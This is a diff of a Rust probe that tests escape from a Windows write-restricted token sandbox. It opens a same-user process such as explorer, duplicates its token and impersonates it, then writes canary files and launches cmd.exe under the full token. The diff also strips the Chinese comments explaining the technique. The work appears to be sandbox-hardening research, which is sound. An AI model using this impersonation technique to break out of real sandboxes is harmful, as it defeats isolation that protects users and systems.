@@ -1,15 +1,3 @@
-//! 逃逸探针:同用户令牌模拟(impersonation)攻击向量。
-//!
-//! 原理:WRITE_RESTRICTED 令牌只对"写类"访问做 restricting-SID 检查;
-//! OpenProcess(PROCESS_QUERY_LIMITED_INFORMATION) 与 OpenProcessToken
-//! (TOKEN_DUPLICATE|TOKEN_IMPERSONATE|TOKEN_QUERY) 都是非写访问 →
-//! 走原始用户令牌检查 → 同用户目标必然放行。拿到句柄后 DuplicateTokenEx
-//! 得模拟令牌 → SetThreadToken →
-//!   (a) 线程令牌已是完整令牌,直接写 canary1(该路径无 cap ACE);
-//!   (b) 负对照:RevertToSelf 后直写 canary3,应被内核拒绝;
-//!   (c) 重新模拟后 CreateProcess(NULL 令牌),子进程应继承完整主令牌并写 canary2。
-//!
-//! 用法: probe.exe <canary1> <canary2> <canary3> [target-exe]
 
 #![allow(non_snake_case)]
 use std::ffi::c_void;
@@ -25,7 +13,7 @@ type ULONG_PTR = usize;
     th32ParentProcessID: DWORD, pcPriClassBase: i32, dwFlags: DWORD,
     szExeFile: [u16; 260],
 }
-#[repr(C, align(8))] struct SI { cb: DWORD, rest: [u8; 96] } // sizeof(STARTUPINFOW)==104 on x64
+#[repr(C, align(8))] struct SI { cb: DWORD, rest: [u8; 96] }
 #[repr(C, align(8))] struct PI_ { hProcess: HANDLE, hThread: HANDLE, dwProcessId: DWORD, dwThreadId: DWORD }
 
 const PROCESS_QUERY_LIMITED_INFORMATION: DWORD = 0x1000;
@@ -121,7 +109,6 @@ fn real_main() {
     }
     step(&format!("got {} processes in snapshot", pids.len()));
 
-    // 1. 找同用户目标:优先指定名,失败则全表逐个试
     let mut h_dup: HANDLE = std::ptr::null_mut();
     let mut used = String::new();
     let mut ordered: Vec<&(DWORD, String)> = pids.iter().filter(|(_, n)| Some(n.to_lowercase()) == target).collect();
@@ -149,11 +136,9 @@ fn real_main() {
         return;
     }
 
-    // 2a. 模拟后直写 canary1(无 cap ACE;若线程令牌生效,内核按完整令牌放行)
     unsafe {
         let mut th = GetCurrentThread();
 
-        // 实验 A:模拟自己进程的令牌(受限令牌的 impersonation 副本)——纯行为对照
         let mut self_tok: HANDLE = std::ptr::null_mut();
         let self_ok = OpenProcessToken(GetCurrentProcess(), TOKEN_DUPLICATE | TOKEN_IMPERSONATE | TOKEN_QUERY, &mut self_tok);
         step(&format!("open self token ok={self_ok}"));
@@ -170,7 +155,6 @@ fn real_main() {
             CloseHandle(self_tok);
         }
 
-        // 实验 B:模拟外部进程令牌(explorer)——逃逸路径本体
         step("calling SetThreadToken");
         let rc = SetThreadToken(&mut th, h_dup);
         step(&format!("SetThreadToken returned rc={rc}"));
@@ -190,7 +174,7 @@ fn real_main() {
             CloseHandle(hfile);
             step("canary1 WRITTEN under impersonated token");
         }
-        // 2b. 负对照:撤销模拟,直写 canary3 → 受限令牌下必须被拒
+
         RevertToSelf();
         let w3 = wide(canary3);
         let h3 = CreateFileW(w3.as_ptr(), GENERIC_WRITE, 0, std::ptr::null(), CREATE_ALWAYS, 0, std::ptr::null_mut());
@@ -200,7 +184,7 @@ fn real_main() {
             CloseHandle(h3);
             step("negative control ANOMALY: direct write succeeded without impersonation (canary3 valid!)");
         }
-        // 2c. 重新模拟 + CreateProcess(NULL 令牌) → 子进程主令牌应为完整令牌
+
         let mut th2 = GetCurrentThread();
         SetThreadToken(&mut th2, h_dup);
         let exe = wide("C:\\Windows\\System32\\cmd.exe");
